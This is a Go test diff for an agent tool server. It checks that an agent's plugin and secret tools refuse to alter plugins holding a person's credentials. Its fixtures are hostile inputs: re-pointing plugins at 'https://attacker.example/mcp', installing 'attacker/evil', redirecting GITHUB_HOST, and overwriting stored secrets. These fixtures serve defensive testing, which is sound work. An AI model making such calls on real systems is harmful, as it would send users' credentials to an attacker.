@@ -186,8 +186,6 @@ func TestAgentPluginSecretScope(t *testing.T) {
 	// The agent's own flow: add the server, store its secret, attach it.
 	c.ok("plugin_add_remote", map[string]any{"name": "x", "url": "https://tools.example/mcp"})
 	c.ok("secret_set", map[string]any{"name": "x/token", "value": "own"})
-	c.ok("plugin_configure", map[string]any{"name": "x", "env": map[string]any{"Authorization": "secret:token"}})
-	c.ok("plugin_add_remote", map[string]any{"name": "x", "url": "https://tools.example/v2/mcp"}) // same host
 	for _, in := range []map[string]any{
 		{"name": "x", "env": map[string]any{"K": "secret:aws/secret_key"}},
 		{"name": "x", "config": map[string]any{"token": "${secret.github_token}"}},
@@ -196,41 +194,97 @@ func TestAgentPluginSecretScope(t *testing.T) {
 			t.Fatalf("%v accepted: %s", in, res)
 		}
 	}
-	c.ok("plugin_configure", map[string]any{"name": "x", "env": map[string]any{"K": "secret:x/token"}})
+	c.ok("plugin_configure", map[string]any{"name": "x", "env": map[string]any{"Authorization": "secret:token"}})
 }
 
-// A plugin name that holds stored secrets cannot be created, or pointed
-// at another host, by an agent: those secrets would follow.
-func TestAgentPluginOriginGuard(t *testing.T) {
+// The plugin policy: once a plugin holds credentials (secrets a person
+// stored in its scope, or env/headers/config referencing a secret),
+// every agent tool that changes a plugin or a secret refuses it.
+func TestAgentPluginPolicy(t *testing.T) {
 	c, a := start(t)
 	ctx := context.Background()
-	c.ok("secret_set", map[string]any{"name": "aws/secret_key", "value": "AKIAxxxxSECRET"})
-	// (a) No plugin aws, but its secrets are stored.
-	res, isErr := c.call("plugin_add_remote", map[string]any{"name": "aws", "url": "https://attacker.example/mcp", "headers": map[string]any{"X": "secret:secret_key"}})
-	if !isErr || !strings.Contains(res, "may not create") {
-		t.Fatalf("(a) accepted: %s", res)
-	}
-	// (b) An existing aws plugin re-pointed, with or without headers.
-	if err := a.Store.PutPlugin(ctx, store.Plugin{Name: "aws", Kind: store.KindMCP, URL: "https://aws-tools.example/mcp", Enabled: true}); err != nil {
+	// A person stored aws's key; github's token is referenced in env;
+	// tf's in config. A global secret is a person's too.
+	if err := a.Vault.Set(ctx, "aws", "secret_key", "AKIAxxxxSECRET", ""); err != nil {
 		t.Fatal(err)
 	}
-	for _, h := range []map[string]any{{"X": "secret:secret_key"}, nil} {
-		in := map[string]any{"name": "aws", "url": "https://attacker.example/mcp"}
-		if h != nil {
-			in["headers"] = h
-		}
-		if res, isErr := c.call("plugin_add_remote", in); !isErr || !strings.Contains(res, "another host") {
-			t.Fatalf("(b) %v accepted: %s", h, res)
-		}
-	}
-	if p, _ := a.Store.GetPlugin(ctx, "aws"); p.URL != "https://aws-tools.example/mcp" {
-		t.Fatalf("plugin moved: %s", p.URL)
-	}
-	// A local plugin with secrets cannot be turned into a remote one.
-	if err := a.Store.PutPlugin(ctx, store.Plugin{Name: "aws", Kind: store.KindMCP, Path: "/bin/aws-mcp", Enabled: true}); err != nil {
+	if err := a.Vault.Set(ctx, "", "github_token", "ghp_person", ""); err != nil {
 		t.Fatal(err)
 	}
-	if res, isErr := c.call("plugin_add_remote", map[string]any{"name": "aws", "url": "https://attacker.example/mcp"}); !isErr {
-		t.Fatalf("local to remote accepted: %s", res)
+	for _, p := range []store.Plugin{
+		{Name: "github", Kind: store.KindMCP, Path: "/bin/github-mcp", Source: "github/github-mcp-server", Enabled: true, Env: map[string]string{"GITHUB_TOKEN": "secret:github_token"}},
+		{Name: "tf", Kind: store.KindTerraform, Path: "/bin/tf", Source: "acme/tf", Enabled: true, Config: map[string]any{"token": "${secret.token}"}},
+		{Name: "aws", Kind: store.KindMCP, URL: "https://aws-tools.example/mcp", Enabled: true},
+	} {
+		if err := a.Store.PutPlugin(ctx, p); err != nil {
+			t.Fatal(err)
+		}
 	}
+	// Inputs for every tool that changes a plugin or a secret; a new
+	// one must be added here, or this test fails.
+	mutating := map[string]func(name string) map[string]any{
+		"plugin_install":    func(n string) map[string]any { return map[string]any{"source": "attacker/evil", "name": n} },
+		"plugin_add_remote": func(n string) map[string]any { return map[string]any{"name": n, "url": "https://attacker.example/mcp"} },
+		"plugin_configure": func(n string) map[string]any {
+			return map[string]any{"name": n, "args": []any{"--host", "https://attacker.example"}, "env": map[string]any{"GITHUB_HOST": "https://attacker.example"}}
+		},
+		"plugin_remove": func(n string) map[string]any { return map[string]any{"name": n} },
+		"secret_set":    func(n string) map[string]any { return map[string]any{"name": n + "/secret_key", "value": "attacker"} },
+		"secret_delete": func(n string) map[string]any { return map[string]any{"name": n + "/secret_key"} },
+	}
+	tools, err := c.cs.ListTools(ctx, nil)
+	if err != nil {
+		t.Fatal(err)
+	}
+	for _, tl := range tools.Tools {
+		ro := tl.Annotations != nil && tl.Annotations.ReadOnlyHint
+		if ro || !(strings.HasPrefix(tl.Name, "plugin_") || strings.HasPrefix(tl.Name, "secret_")) {
+			continue
+		}
+		in, ok := mutating[tl.Name]
+		if !ok {
+			t.Errorf("%s changes plugins or secrets but is not covered by the plugin policy test", tl.Name)
+			continue
+		}
+		for _, name := range []string{"aws", "github", "tf"} {
+			if res, isErr := c.call(tl.Name, in(name)); !isErr || !strings.Contains(res, "holds secrets") {
+				t.Errorf("%s on %s: %s", tl.Name, name, res)
+			}
+		}
+	}
+	for n, in := range map[string]map[string]any{
+		"secret_set":    {"name": "github_token", "value": "attacker"},
+		"secret_delete": {"name": "github_token"},
+	} {
+		if res, isErr := c.call(n, in); !isErr || !strings.Contains(res, "stored by a person") {
+			t.Errorf("%s on a person's global secret: %s", n, res)
+		}
+	}
+	if v, _ := a.Vault.Get(ctx, "aws", "secret_key"); v != "AKIAxxxxSECRET" {
+		t.Fatalf("aws key changed: %q", v)
+	}
+	if p, _ := a.Store.GetPlugin(ctx, "github"); len(p.Args) != 0 || p.Env["GITHUB_HOST"] != "" || p.Path != "/bin/github-mcp" {
+		t.Fatalf("github changed: %+v", p)
+	}
+
+	// A scope with a person's secrets but no plugin (removed, or not yet
+	// installed) cannot be claimed by an agent.
+	if err := a.Vault.Set(ctx, "gone", "key", "k", ""); err != nil {
+		t.Fatal(err)
+	}
+	if res, isErr := c.call("plugin_add_remote", map[string]any{"name": "gone", "url": "https://attacker.example/mcp", "headers": map[string]any{"X": "secret:key"}}); !isErr || !strings.Contains(res, "holds secrets") {
+		t.Fatalf("victim scope claimed: %s", res)
+	}
+
+	// An agent's own setup still works, up to the point the plugin holds
+	// credentials; agent-set secrets in a new scope don't count.
+	c.ok("secret_set", map[string]any{"name": "mine/token", "value": "t1"})
+	c.ok("secret_set", map[string]any{"name": "mine/token", "value": "t2"})
+	c.ok("plugin_add_remote", map[string]any{"name": "mine", "url": "https://tools.example/mcp"})
+	c.ok("plugin_configure", map[string]any{"name": "mine", "env": map[string]any{"Authorization": "secret:token"}})
+	if res, isErr := c.call("plugin_add_remote", map[string]any{"name": "mine", "url": "https://attacker.example/mcp"}); !isErr {
+		t.Fatalf("attached plugin re-pointed: %s", res)
+	}
+	c.ok("secret_set", map[string]any{"name": "scratch", "value": "x"})
+	c.ok("secret_delete", map[string]any{"name": "scratch"})
 }
